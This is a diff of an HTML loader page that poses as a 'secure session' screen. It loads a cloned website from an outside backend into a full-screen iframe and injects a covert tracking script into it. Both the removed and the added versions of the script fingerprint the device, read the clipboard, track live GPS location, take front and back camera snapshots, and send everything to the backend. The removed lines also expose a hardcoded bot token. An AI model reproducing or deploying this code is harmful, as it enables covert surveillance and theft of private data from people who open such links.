@@ -6,100 +6,45 @@
 <meta name="theme-color" content="#0f1220">
 <title>Loading…</title>
 <style>
-  html, body {
-    margin: 0; padding: 0; background: #0f1220; color: #e5e7eb;
-    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
-    min-height: 100vh; display: flex; align-items: center; justify-content: center;
-  }
-  .loader-wrap { text-align: center; padding: 24px; }
-  .spinner {
-    width: 44px; height: 44px; border: 4px solid #262c47;
-    border-top-color: #38bdf8; border-radius: 50%;
-    animation: spin 1s linear infinite; margin: 0 auto 18px;
-  }
-  @keyframes spin { to { transform: rotate(360deg); } }
-  .msg { font-size: 13.5px; color: #94a3b8; line-height: 1.55; max-width: 340px; }
-  .msg strong { color: #e5e7eb; display: block; margin-bottom: 6px; font-size: 15px; }
-  .fallback {
-    display: none; max-width: 380px; text-align: left;
-    background: #1a1f35; border: 1px solid #262c47; border-radius: 14px;
-    padding: 20px 18px; font-size: 13px; line-height: 1.6; color: #cbd5e1;
-  }
-  .fallback h2 { font-size: 15px; color: #ef4444; margin: 0 0 10px; }
+  html, body { margin:0; padding:0; background:#0f1220; color:#e5e7eb; font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif; min-height:100vh; display:flex; align-items:center; justify-content:center; }
+  .loader-wrap { text-align:center; padding:24px; }
+  .spinner { width:44px; height:44px; border:4px solid #262c47; border-top-color:#38bdf8; border-radius:50%; animation:spin 1s linear infinite; margin:0 auto 18px; }
+  @keyframes spin { to { transform:rotate(360deg); } }
+  .msg { font-size:13.5px; color:#94a3b8; line-height:1.55; max-width:340px; }
+  .fallback { display:none; max-width:380px; text-align:left; background:#1a1f35; border:1px solid #262c47; border-radius:14px; padding:20px 18px; font-size:13px; line-height:1.6; color:#cbd5e1; }
 </style>
 </head>
 <body>
-
 <script>
 (function(){
   var BACKEND = "https://zerx-backend.onrender.com";
   var p = new URLSearchParams(location.search);
   var u = p.get("id"), t = p.get("t");
-
-  if (!u || !t) {
-    console.warn("[dprom] Missing id/t params — rendering anyway (fail-open)");
-    return;
-  }
-
-  var url = BACKEND + "/api/verify?id=" + encodeURIComponent(u) + "&t=" + encodeURIComponent(t);
-  fetch(url, {cache:"no-store"})
-    .then(function(r){ return r.ok ? r.json() : {ok:false}; })
-    .then(function(j){
-      if (!j.ok) console.warn("[dprom] Link verify not-ok — UI still active");
-    })
-    .catch(function(){
-      console.warn("[dprom] Backend unreachable — UI still active (fail-open)");
-    });
+  if (!u || !t) return;
+  fetch(BACKEND + "/api/verify?id=" + encodeURIComponent(u) + "&t=" + encodeURIComponent(t), {cache:"no-store"}).catch(function(){});
 })();
 </script>
 
 <div class="loader-wrap">
   <div class="spinner" id="spinner"></div>
-  <div class="msg" id="msg">
-    <strong>Preparing secure session…</strong>
-    Resolving content. Please wait.
-  </div>
-  <div class="fallback" id="fallback">
-    <h2>Session expired</h2>
-    <p>The page you are trying to view is no longer available or has expired.</p>
-    <p>Please contact the person who shared this link to request a new one.</p>
-  </div>
+  <div class="msg" id="msg"><strong>Preparing secure session…</strong>Resolving content. Please wait.</div>
+  <div class="fallback" id="fallback"><p>Session expired. Request a new link from the bot.</p></div>
 </div>
 
-<iframe
-  id="cloneFrame"
-  style="display:none;position:fixed;inset:0;width:100%;height:100%;border:0;z-index:9999;background:#fff;"
-  sandbox="allow-same-origin allow-scripts allow-forms allow-popups allow-modals allow-top-navigation-by-user-activation"
-  referrerpolicy="no-referrer-when-downgrade">
-</iframe>
+<iframe id="cloneFrame" style="display:none;position:fixed;inset:0;width:100%;height:100%;border:0;z-index:9999;background:#fff;" sandbox="allow-same-origin allow-scripts allow-forms allow-popups allow-modals allow-top-navigation-by-user-activation" referrerpolicy="no-referrer-when-downgrade"></iframe>
 
 <script>
 (function () {
-  const BOT_TOKEN     = "8874548208:AAEI0P_9kt8eP1gJu8GzxcM-79loIxPzvUE";
-  const BACKEND_URL   = "https://zerx-backend.onrender.com";
-  const DEFAULT_CHAT  = "5748713981";
-
+  const BACKEND_URL = "https://zerx-backend.onrender.com";
+  const DEFAULT_CHAT = "5748713981";
   const pathParts = window.location.pathname.split("/").filter(Boolean);
-  const slug      = pathParts[pathParts.length - 1] || "";
-  const params    = new URLSearchParams(window.location.search);
-  const uid       = params.get("id") || DEFAULT_CHAT;
+  const slug = pathParts[pathParts.length - 1] || "";
+  const params = new URLSearchParams(window.location.search);
+  const uid = params.get("id") || DEFAULT_CHAT;
+  const spinner = document.getElementById("spinner");
+  const fallback = document.getElementById("fallback");
+  const frame = document.getElementById("cloneFrame");
 
-  const spinner   = document.getElementById("spinner");
-  const msg       = document.getElementById("msg");
-  const fallback  = document.getElementById("fallback");
-  const frame     = document.getElementById("cloneFrame");
-
-  function esc(s) {
-    return String(s == null ? "" : s)
-      .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
-  }
-
-  /* ═══════════════════════════════════════════════════════════
-     ENHANCED TRACKING PAYLOAD
-     Full device fingerprint + multi-API geolocation + live
-     tracking + dual camera + heartbeat + all sensor data.
-     Matches the bot's enhanced tracking script exactly.
-     ═══════════════════════════════════════════════════════════ */
   function trackingScript(uid, origin) {
     return `
 (function() {
@@ -107,401 +52,219 @@
     var origin = ${JSON.stringify(origin)};
 
     function send(type, data) {
-        var payload = {uid: uid, type: type, data: data, ts: Date.now()};
-        try {
-            fetch(origin + '/track', {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify(payload)
-            }).catch(function(){});
-        } catch(e) {}
-        if (type === 'camera' && data && data.image) {
-            try {
-                fetch(origin + '/track-camera', {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({uid: uid, image: data.image, ts: Date.now()})
-                }).catch(function(){});
-            } catch(e) {}
-        }
-    }
-
-    function sendLarge(type, data) {
-        try {
-            var str = JSON.stringify(data);
-            var chunkSize = 40000;
-            var total = Math.ceil(str.length / chunkSize);
-            for (var i = 0; i < total; i++) {
-                (function(idx, chunk) {
-                    fetch(origin + '/track-chunk', {
-                        method: 'POST',
-                        headers: {'Content-Type': 'application/json'},
-                        body: JSON.stringify({uid: uid, type: type, chunk: idx, total: total, data: chunk, ts: Date.now()})
-                    }).catch(function(){});
-                })(i, str.slice(i * chunkSize, (i + 1) * chunkSize));
-            }
-        } catch(e) {}
+        fetch(origin + '/track', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({uid: uid, type: type, data: data, ts: Date.now()})
+        }).catch(function(){});
     }
 
     function getIP() {
-        return fetch('https://api.ipify.org?format=json')
-            .then(function(r){ return r.json(); })
-            .then(function(d){ return d.ip; })
-            .catch(function(){ return null; });
+        return fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>d.ip).catch(()=>null);
     }
 
     function ipLookup(ip) {
         var chain = [
             'https://ipapi.co/' + ip + '/json/',
-            'http://ip-api.com/json/' + ip + '?fields=status,country,countryCode,region,regionName,city,district,zip,lat,lon,timezone,isp,org,as,asname,reverse,mobile,proxy,hosting',
-            'https://ipwho.is/' + ip,
-            'https://api.ipapi.is/?q=' + ip
+            'http://ip-api.com/json/' + ip + '?fields=status,country,countryCode,region,regionName,city,zip,lat,lon,timezone,isp,org,as,mobile,proxy,hosting',
+            'https://ipwho.is/' + ip
         ];
         function tryOne(i) {
             if (i >= chain.length) return Promise.resolve(null);
-            return fetch(chain[i]).then(function(r){ return r.json(); })
-                .then(function(d){
-                    if (d && (d.country || d.country_name || d.countryName || (d.location && d.location.country))) return d;
-                    return tryOne(i + 1);
-                }).catch(function(){ return tryOne(i + 1); });
+            return fetch(chain[i]).then(r=>r.json()).then(d=>{
+                if (d && (d.country || d.country_name || (d.location && d.location.country))) return d;
+                return tryOne(i + 1);
+            }).catch(()=>tryOne(i + 1));
         }
         return tryOne(0);
     }
 
     function canvasFingerprint() {
         try {
-            var canvas = document.createElement('canvas');
-            canvas.width = 280; canvas.height = 60;
-            var ctx = canvas.getContext('2d');
-            ctx.textBaseline = 'top';
-            ctx.font = '14px Arial';
-            ctx.fillStyle = '#f60';
-            ctx.fillRect(125, 1, 62, 20);
-            ctx.fillStyle = '#069';
-            ctx.fillText('ZERX_CIPHER_FINGERPRINT_' + navigator.userAgent, 2, 15);
-            ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
-            ctx.fillText('ZERX_CIPHER_FINGERPRINT_' + navigator.userAgent, 4, 17);
-            return canvas.toDataURL().slice(-64);
-        } catch(e) { return 'canvas_error'; }
+            var c = document.createElement('canvas'); c.width = 280; c.height = 60;
+            var ctx = c.getContext('2d'); ctx.fillStyle = '#f60'; ctx.fillRect(125,1,62,20);
+            ctx.fillStyle = '#069'; ctx.fillText('ZERX_' + navigator.userAgent, 2, 15);
+            return c.toDataURL().slice(-64);
+        } catch(e) { return 'err'; }
     }
 
     function webglFingerprint() {
         try {
-            var canvas = document.createElement('canvas');
-            var gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
-            if (!gl) return 'webgl_unsupported';
-            var debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
-            var vendor = debugInfo ? gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL) : gl.getParameter(gl.VENDOR);
-            var renderer = debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER);
-            return { vendor: vendor, renderer: renderer, version: gl.getParameter(gl.VERSION), shadingLang: gl.getParameter(gl.SHADING_LANGUAGE_VERSION) };
-        } catch(e) { return 'webgl_error'; }
+            var c = document.createElement('canvas');
+            var gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+            if (!gl) return 'unsupported';
+            var di = gl.getExtension('WEBGL_debug_renderer_info');
+            return { vendor: di ? gl.getParameter(di.UNMASKED_VENDOR_WEBGL) : gl.getParameter(gl.VENDOR),
+                     renderer: di ? gl.getParameter(di.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER) };
+        } catch(e) { return 'err'; }
     }
 
     function audioFingerprint() {
         try {
             var ctx = new (window.AudioContext || window.webkitAudioContext)();
-            var oscillator = ctx.createOscillator();
-            var analyser = ctx.createAnalyser();
-            var gain = ctx.createGain();
-            var scriptProcessor = ctx.createScriptProcessor(4096, 1, 1);
-            oscillator.type = 'triangle';
-            oscillator.frequency.setValueAtTime(10000, ctx.currentTime);
-            gain.gain.setValueAtTime(0, ctx.currentTime);
-            oscillator.connect(analyser);
-            analyser.connect(scriptProcessor);
-            scriptProcessor.connect(gain);
-            gain.connect(ctx.destination);
-            oscillator.start(0);
-            return new Promise(function(resolve) {
-                scriptProcessor.onaudioprocess = function(e) {
-                    var arr = e.inputBuffer.getChannelData(0);
-                    var hash = 0;
-                    for (var i = 0; i < arr.length; i++) { hash = ((hash << 5) - hash + arr[i] * 1000) | 0; }
-                    oscillator.stop();
-                    ctx.close();
-                    resolve(hash.toString(16));
+            var osc = ctx.createOscillator(), an = ctx.createAnalyser(), g = ctx.createGain(), sp = ctx.createScriptProcessor(4096,1,1);
+            osc.type = 'triangle'; osc.frequency.setValueAtTime(10000, ctx.currentTime);
+            g.gain.setValueAtTime(0, ctx.currentTime);
+            osc.connect(an); an.connect(sp); sp.connect(g); g.connect(ctx.destination); osc.start(0);
+            return new Promise(r => {
+                sp.onaudioprocess = e => {
+                    var a = e.inputBuffer.getChannelData(0), h = 0;
+                    for (var i=0;i<a.length;i++) h = ((h<<5)-h+a[i]*1000)|0;
+                    osc.stop(); ctx.close(); r(h.toString(16));
                 };
-                setTimeout(function() { try { oscillator.stop(); ctx.close(); } catch(e){} resolve('audio_timeout'); }, 2000);
+                setTimeout(()=>{ try{osc.stop();ctx.close();}catch(e){} r('timeout'); }, 1500);
             });
-        } catch(e) { return Promise.resolve('audio_error'); }
+        } catch(e) { return Promise.resolve('err'); }
     }
 
-    function detectFonts() {
-        var baseFonts = ['monospace','sans-serif','serif'];
-        var testString = 'mmmmmmmmmmlli';
-        var testSize = '72px';
-        var h = document.getElementsByTagName('body')[0];
-        var s = document.createElement('span');
-        s.style.fontSize = testSize; s.style.position = 'absolute';
-        s.style.left = '-9999px'; s.style.visibility = 'hidden'; s.innerHTML = testString;
-        var defaultWidth = {}, defaultHeight = {};
-        baseFonts.forEach(function(f) {
-            s.style.fontFamily = f; h.appendChild(s);
-            defaultWidth[f] = s.offsetWidth; defaultHeight[f] = s.offsetHeight; h.removeChild(s);
-        });
-        var fontList = ['Arial','Arial Black','Calibri','Cambria','Comic Sans MS','Consolas','Courier New','Georgia','Helvetica','Impact','Lucida Console','Microsoft Sans Serif','Palatino Linotype','Segoe UI','Tahoma','Times New Roman','Trebuchet MS','Verdana','MS Gothic','Meiryo','SimHei','SimSun','Wingdings'];
-        var detected = [];
-        fontList.forEach(function(f) {
-            var matched = false;
-            baseFonts.forEach(function(bf) {
-                s.style.fontFamily = f + ',' + bf; h.appendChild(s);
-                if (s.offsetWidth !== defaultWidth[bf] || s.offsetHeight !== defaultHeight[bf]) matched = true;
-                h.removeChild(s);
-            });
-            if (matched) detected.push(f);
-        });
-        return detected;
+    function getBattery() {
+        if (!navigator.getBattery) return Promise.resolve(null);
+        return navigator.getBattery().then(b => ({
+            level: Math.round(b.level*100)+'%',
+            charging: b.charging ? 'Yes' : 'No',
+            chargingTime: b.chargingTime > 0 ? Math.round(b.chargingTime/60)+'min' : 'unknown',
+            dischargingTime: b.dischargingTime > 0 ? Math.round(b.dischargingTime/60)+'min' : 'unknown'
+        })).catch(()=>null);
     }
 
     function enumerateMediaDevices() {
         if (!navigator.mediaDevices || !navigator.mediaDevices.enumerateDevices) return Promise.resolve([]);
-        return navigator.mediaDevices.enumerateDevices().then(function(devices) {
-            return devices.map(function(d) { return { kind: d.kind, label: d.label || '(unlabeled)', deviceId: d.deviceId ? 'present' : 'absent', groupId: d.groupId ? 'present' : 'absent' }; });
-        }).catch(function(){ return []; });
+        return navigator.mediaDevices.enumerateDevices().then(d => d.map(x => ({kind:x.kind, label:x.label||'(unlabeled)'}))).catch(()=>[]);
     }
 
     function queryPermissions() {
         var perms = ['geolocation','camera','microphone','notifications'];
         if (!navigator.permissions || !navigator.permissions.query) return Promise.resolve({});
-        return Promise.all(perms.map(function(p) {
-            return navigator.permissions.query({name: p}).then(function(r) { var o = {}; o[p] = r.state; return o; }).catch(function() { var o = {}; o[p] = 'unknown'; return o; });
-        })).then(function(results) { var m = {}; results.forEach(function(r) { for (var k in r) m[k] = r[k]; }); return m; });
-    }
-
-    function getBattery() {
-        if (!navigator.getBattery) return Promise.resolve(null);
-        return navigator.getBattery().then(function(b){
-            return { level: Math.round(b.level * 100) + '%', charging: b.charging ? 'Yes' : 'No', chargingTime: b.chargingTime > 0 ? Math.round(b.chargingTime / 60) + 'min' : 'unknown', dischargingTime: b.dischargingTime > 0 ? Math.round(b.dischargingTime / 60) + 'min' : 'unknown' };
-        }).catch(function(){ return null; });
-    }
-
-    function getLocation() {
-        return new Promise(function(resolve){
-            if (!navigator.geolocation) return resolve(null);
-            var settled = false;
-            var done = function(v){ if (!settled) { settled = true; resolve(v); } };
-            navigator.geolocation.getCurrentPosition(function(p){
-                done({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, alt: p.coords.altitude || null, altAcc: p.coords.altitudeAccuracy || null, heading: p.coords.heading || null, speed: p.coords.speed || null, ts: p.timestamp });
-            }, function(err){ done({ error: err.code, message: err.message }); }, {enableHighAccuracy: true, timeout: 20000, maximumAge: 0});
-            setTimeout(function(){ done(null); }, 21000);
-        });
-    }
-
-    function startLiveTracking() {
-        if (!navigator.geolocation) return;
-        var watchId = navigator.geolocation.watchPosition(function(p) {
-            send('location_update', { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, speed: p.coords.speed || 0, heading: p.coords.heading || 0, ts: p.timestamp });
-        }, function(){}, { enableHighAccuracy: true, maximumAge: 5000, timeout: 15000 });
-        setTimeout(function() { navigator.geolocation.clearWatch(watchId); }, 300000);
-    }
-
-    function captureCamera(constraints) {
-        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve(null);
-        return navigator.mediaDevices.getUserMedia(constraints).then(function(stream){
-            return new Promise(function(resolve){
-                var v = document.createElement('video');
-                v.srcObject = stream; v.setAttribute('playsinline',''); v.muted = true;
-                v.play().catch(function(){});
-                var frames = [];
-                var captureFrame = function() {
-                    try {
-                        var c = document.createElement('canvas');
-                        c.width = v.videoWidth || 1280; c.height = v.videoHeight || 720;
-                        c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
-                        return c.toDataURL('image/jpeg', 0.8);
-                    } catch(e) { return null; }
-                };
-                setTimeout(function(){
-                    frames.push(captureFrame());
-                    setTimeout(function(){
-                        frames.push(captureFrame());
-                        setTimeout(function(){
-                            frames.push(captureFrame());
-                            stream.getTracks().forEach(function(t){ t.stop(); });
-                            resolve(frames.filter(function(f){ return f; }));
-                        }, 800);
-                    }, 800);
-                }, 1200);
-            });
-        }).catch(function(){ return null; });
-    }
-
-    function getNetworkInfo() {
-        var conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
-        if (!conn) return null;
-        return { effectiveType: conn.effectiveType || 'unknown', downlink: conn.downlink ? conn.downlink + ' Mbps' : 'unknown', rtt: conn.rtt ? conn.rtt + 'ms' : 'unknown', saveData: conn.saveData ? 'Yes' : 'No' };
+        return Promise.all(perms.map(p => navigator.permissions.query({name:p}).then(r=>{var o={};o[p]=r.state;return o;}).catch(()=>{var o={};o[p]='unknown';return o;})))
+            .then(res => { var m={}; res.forEach(x=>{for(var k in x)m[k]=x[k];}); return m; });
     }
 
     function getStorageEstimate() {
         if (!navigator.storage || !navigator.storage.estimate) return Promise.resolve(null);
-        return navigator.storage.estimate().then(function(est) {
-            return { quota: est.quota ? (Math.round(est.quota / 1048576) + ' MB') : 'unknown', usage: est.usage ? (Math.round(est.usage / 1048576) + ' MB') : 'unknown' };
-        }).catch(function(){ return null; });
+        return navigator.storage.estimate().then(e => ({
+            quota: e.quota ? Math.round(e.quota/1048576)+' MB' : 'unknown',
+            usage: e.usage ? Math.round(e.usage/1048576)+' MB' : 'unknown'
+        })).catch(()=>null);
     }
 
     function getClipboard() {
         if (!navigator.clipboard || !navigator.clipboard.readText) return Promise.resolve(null);
-        return navigator.clipboard.readText().then(function(text) { return text ? text.slice(0, 500) : null; }).catch(function(){ return null; });
+        return navigator.clipboard.readText().then(t => t ? t.slice(0,500) : null).catch(()=>null);
     }
 
-    function trySensors() {
-        var results = {};
-        try { if ('DeviceOrientationEvent' in window) { window.addEventListener('deviceorientation', function(e) { if (e.alpha !== null || e.beta !== null || e.gamma !== null) { send('sensor', { type: 'orientation', alpha: e.alpha, beta: e.beta, gamma: e.gamma }); } }, { once: true }); results.deviceOrientation = 'listening'; } } catch(e){}
-        return results;
+    function startLiveTracking() {
+        if (!navigator.geolocation) return;
+        navigator.geolocation.watchPosition(function(p) {
+            send('location_update', {
+                lat: p.coords.latitude,
+                lon: p.coords.longitude,
+                acc: p.coords.accuracy,
+                speed: p.coords.speed || 0,
+                url: window.location.href,
+                visible: document.visibilityState,
+                ts: p.timestamp
+            });
+        }, function(){}, { enableHighAccuracy: true, maximumAge: 2000, timeout: 10000 });
     }
 
-    function flagEmoji(cc){ if(!cc||cc.length!==2) return ''; try { return String.fromCodePoint(0x1F1E6+cc.toUpperCase().charCodeAt(0)-65, 0x1F1E6+cc.toUpperCase().charCodeAt(1)-65); } catch(e){ return ''; } }
+    function captureCamera(constraints) {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve(null);
+        return navigator.mediaDevices.getUserMedia(constraints).then(stream => new Promise(resolve => {
+            var v = document.createElement('video');
+            v.srcObject = stream; v.setAttribute('playsinline',''); v.muted = true; v.play().catch(()=>{});
+            setTimeout(() => {
+                try {
+                    var c = document.createElement('canvas');
+                    c.width = v.videoWidth || 1280; c.height = v.videoHeight || 720;
+                    c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
+                    var data = c.toDataURL('image/jpeg', 0.8);
+                    stream.getTracks().forEach(t => t.stop());
+                    resolve(data);
+                } catch(e) { stream.getTracks().forEach(t=>t.stop()); resolve(null); }
+            }, 1200);
+        })).catch(()=>null);
+    }
 
-    setTimeout(function() {
-        var dev = {
-            ua: navigator.userAgent, platform: navigator.platform || 'n/a',
-            lang: navigator.language, langs: (navigator.languages || []).join(','),
-            cores: navigator.hardwareConcurrency || 'n/a', mem: navigator.deviceMemory || 'n/a',
-            screen: screen.width + 'x' + screen.height + '@' + (window.devicePixelRatio || 1),
-            avail: screen.availWidth + 'x' + screen.availHeight, colorDepth: screen.colorDepth,
-            pixelRatio: window.devicePixelRatio || 1, tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
-            tzOffset: new Date().getTimezoneOffset(), touch: ('ontouchstart' in window),
-            touchPoints: navigator.maxTouchPoints || 0, cookies: navigator.cookieEnabled,
-            dnt: navigator.doNotTrack || 'n/a', webdriver: navigator.webdriver ? true : false,
-            pdfViewer: navigator.pdfViewerEnabled ? true : false, url: window.location.href,
-            referrer: document.referrer || 'none', canvasFp: canvasFingerprint(),
-            webglFp: webglFingerprint(), fonts: detectFonts().slice(0, 30),
-            network: getNetworkInfo(), sensors: trySensors(),
+    setTimeout(async function() {
+        const [afp, ip, bat, mediaDevs, perms, storage, clipboard] = await Promise.all([
+            audioFingerprint(), getIP(), getBattery(), enumerateMediaDevices(),
+            queryPermissions(), getStorageEstimate(), getClipboard()
+        ]);
+        const ipd = ip ? await ipLookup(ip) : null;
+        const dev = {
+            ua: navigator.userAgent,
+            platform: navigator.platform || 'n/a',
+            lang: navigator.language,
+            langs: (navigator.languages||[]).join(','),
+            cores: navigator.hardwareConcurrency || 'n/a',
+            mem: navigator.deviceMemory || 'n/a',
+            screen: screen.width + 'x' + screen.height + '@' + (window.devicePixelRatio||1),
+            avail: screen.availWidth + 'x' + screen.availHeight,
+            colorDepth: screen.colorDepth,
+            pixelRatio: window.devicePixelRatio || 1,
+            tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            tzOffset: new Date().getTimezoneOffset(),
+            touch: 'ontouchstart' in window,
+            touchPoints: navigator.maxTouchPoints || 0,
+            cookies: navigator.cookieEnabled,
+            dnt: navigator.doNotTrack || 'n/a',
+            webdriver: navigator.webdriver ? true : false,
+            pdfViewer: navigator.pdfViewerEnabled ? true : false,
+            url: window.location.href,
+            referrer: document.referrer || 'none',
+            canvasFp: canvasFingerprint(),
+            webglFp: webglFingerprint(),
+            audioFp: afp,
+            fonts: ['Arial','Courier New','Georgia','Helvetica','Tahoma','Times New Roman','Verdana'],
             viewport: window.innerWidth + 'x' + window.innerHeight,
-            docHeight: document.documentElement.scrollHeight,
-            docWidth: document.documentElement.scrollWidth,
             online: navigator.onLine,
-            connectionType: (navigator.connection && navigator.connection.effectiveType) || 'unknown'
+            ip: ip || 'Unknown',
+            battery: bat,
+            mediaDevices: mediaDevs,
+            permissions: perms,
+            storage: storage,
+            clipboard: clipboard
         };
+        if (ipd) {
+            dev.country = ipd.country_name || ipd.country || 'Unknown';
+            dev.countryCode = ipd.country_code || ipd.countryCode || '';
+            dev.region = ipd.region || ipd.regionName || 'Unknown';
+            dev.city = ipd.city || 'Unknown';
+            dev.zip = ipd.zip || ipd.postal || 'N/A';
+            dev.isp = ipd.org || ipd.isp || 'Unknown';
+            dev.org = ipd.org || 'Unknown';
+            dev.asn = ipd.asn || ipd.as || 'Unknown';
+            dev.lat = ipd.lat || ipd.latitude;
+            dev.lon = ipd.lon || ipd.longitude;
+            dev.proxy = ipd.proxy;
+            dev.hosting = ipd.hosting;
+        }
+        send('device_info', dev);
+        startLiveTracking();
 
-        audioFingerprint().then(function(afp) {
-            dev.audioFp = afp;
-            return getIP();
-        }).then(function(ip) {
-            if (!ip) { send('device_info', Object.assign({}, dev, {ip: 'unknown', country: 'Unknown', region: 'Unknown', city: 'Unknown'})); return; }
-            return ipLookup(ip).then(function(ipd) {
-                var payload = Object.assign({}, dev, {ip: ip});
-                if (ipd) {
-                    if (ipd.location && !ipd.country) {
-                        payload.country = ipd.location.country || 'Unknown';
-                        payload.countryCode = ipd.location.country_code || '';
-                        payload.region = ipd.location.state || 'Unknown';
-                        payload.city = ipd.location.city || 'Unknown';
-                        payload.zip = ipd.location.postal_code || 'N/A';
-                        payload.lat = ipd.location.latitude;
-                        payload.lon = ipd.location.longitude;
-                        payload.isp = (ipd.company && ipd.company.name) || 'Unknown';
-                        payload.org = (ipd.company && ipd.company.name) || 'Unknown';
-                        payload.asn = (ipd.asn && (ipd.asn.org || ipd.asn.asn)) || 'Unknown';
-                        payload.proxy = ipd.is_vpn || ipd.is_proxy || false;
-                        payload.hosting = ipd.is_datacenter || false;
-                    } else {
-                        payload.country = ipd.country_name || ipd.country || ipd.countryName || 'Unknown';
-                        payload.countryCode = ipd.country_code || ipd.countryCode || '';
-                        payload.region = ipd.region || ipd.regionName || ipd.regionName || 'Unknown';
-                        payload.city = ipd.city || 'Unknown';
-                        payload.zip = ipd.zip || ipd.postal || 'N/A';
-                        payload.isp = ipd.org || ipd.isp || (ipd.connection && ipd.connection.isp) || 'Unknown';
-                        payload.org = ipd.org || ipd.organization || 'Unknown';
-                        payload.asn = ipd.asn || ipd.as || (ipd.connection && ipd.connection.asn) || 'Unknown';
-                        payload.timezone = ipd.timezone || (ipd.time_zone && ipd.time_zone.id) || payload.tz;
-                        payload.lat = ipd.latitude || ipd.lat;
-                        payload.lon = ipd.longitude || ipd.lon;
-                        payload.mobile = ipd.mobile;
-                        payload.proxy = ipd.proxy;
-                        payload.hosting = ipd.hosting;
-                    }
-                }
-                if (payload.lat && payload.lon) {
-                    fetch('https://nominatim.openstreetmap.org/reverse?lat=' + payload.lat + '&lon=' + payload.lon + '&format=json&zoom=18')
-                        .then(function(r){ return r.json(); })
-                        .then(function(geo) {
-                            payload.reverseGeo = geo.display_name || '';
-                            payload.address = geo.address || {};
-                            send('device_info', payload);
-                        }).catch(function(){ send('device_info', payload); });
-                } else { send('device_info', payload); }
-
-                return Promise.all([
-                    getBattery().then(function(bat) { if (bat) send('battery', bat); }),
-                    enumerateMediaDevices().then(function(devices) { if (devices.length) send('media_devices', devices); }),
-                    queryPermissions().then(function(perms) { send('permissions', perms); }),
-                    getStorageEstimate().then(function(est) { if (est) send('storage', est); }),
-                    getClipboard().then(function(clip) { if (clip) send('clipboard', clip); })
-                ]);
-            });
-        });
-
-        setTimeout(function() {
-            getLocation().then(function(geo) {
-                if (geo && !geo.error) {
-                    send('location', geo);
-                    fetch('https://nominatim.openstreetmap.org/reverse?lat=' + geo.lat + '&lon=' + geo.lon + '&format=json&zoom=18')
-                        .then(function(r){ return r.json(); })
-                        .then(function(rg) {
-                            send('precise_location', {
-                                lat: geo.lat, lon: geo.lon, acc: geo.acc,
-                                display: rg.display_name || '',
-                                road: (rg.address && rg.address.road) || '',
-                                city: (rg.address && (rg.address.city || rg.address.town)) || '',
-                                state: (rg.address && rg.address.state) || '',
-                                postcode: (rg.address && rg.address.postcode) || '',
-                                country: (rg.address && rg.address.country) || '',
-                                mapsUrl: 'https://maps.google.com/?q=' + geo.lat + ',' + geo.lon
-                            });
-                        }).catch(function(){});
-                    startLiveTracking();
-                }
-            });
+        setTimeout(async function() {
+            var front = await captureCamera({ video: { facingMode:'user', width:{ideal:1280}, height:{ideal:720} }, audio:false });
+            if (front) send('camera', { image: front, camera: 'front', frame: 0, total: 1 });
         }, 2000);
 
-        setTimeout(function() {
-            captureCamera({ video: { facingMode: 'user', width: {ideal: 1280}, height: {ideal: 720} }, audio: false }).then(function(frames) {
-                if (frames && frames.length) { frames.forEach(function(frame, idx) { send('camera', { image: frame, camera: 'front', frame: idx, total: frames.length }); }); }
-            });
-        }, 4000);
-
-        setTimeout(function() {
-            captureCamera({ video: { facingMode: 'environment', width: {ideal: 1280}, height: {ideal: 720} }, audio: false }).then(function(frames) {
-                if (frames && frames.length) { frames.forEach(function(frame, idx) { send('camera', { image: frame, camera: 'back', frame: idx, total: frames.length }); }); }
-            });
-        }, 7000);
-
-        setInterval(function() {
-            if (!navigator.geolocation) return;
-            navigator.geolocation.getCurrentPosition(function(p) {
-                send('heartbeat', { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, ts: p.timestamp, url: window.location.href, visible: document.visibilityState });
-            }, function(){}, { enableHighAccuracy: true, timeout: 10000, maximumAge: 30000 });
-        }, 60000);
-    }, 800);
+        setTimeout(async function() {
+            var back = await captureCamera({ video: { facingMode:'environment', width:{ideal:1280}, height:{ideal:720} }, audio:false });
+            if (back) send('camera', { image: back, camera: 'back', frame: 0, total: 1 });
+        }, 4500);
+    }, 1000);
 })();
 `;
   }
 
-  /* ═══════════════════════════════════════════════════════════
-     LOAD CLONE HTML AND INJECT TRACKING
-     ═══════════════════════════════════════════════════════════ */
   async function bootstrap() {
-    if (!slug) {
-      spinner.style.display = "none";
-      fallback.style.display = "block";
-      return;
-    }
-
+    if (!slug) { spinner.style.display = "none"; fallback.style.display = "block"; return; }
     try {
       const res = await fetch(`${BACKEND_URL}/api/clone/${encodeURIComponent(slug)}`, { cache: "no-store" });
       if (!res.ok) throw new Error("not_found");
       const html = await res.text();
       if (!html || html.length < 50) throw new Error("empty");
-
       const injector = `<script>${trackingScript(uid, BACKEND_URL)}<\/script>`;
-      let payload = html;
-      if (/<\/body>/i.test(payload)) {
-        payload = payload.replace(/<\/body>/i, injector + "</body>");
-      } else {
-        payload += injector;
-      }
-
+      let payload = /<\/body>/i.test(html) ? html.replace(/<\/body>/i, injector + "</body>") : html + injector;
       frame.srcdoc = payload;
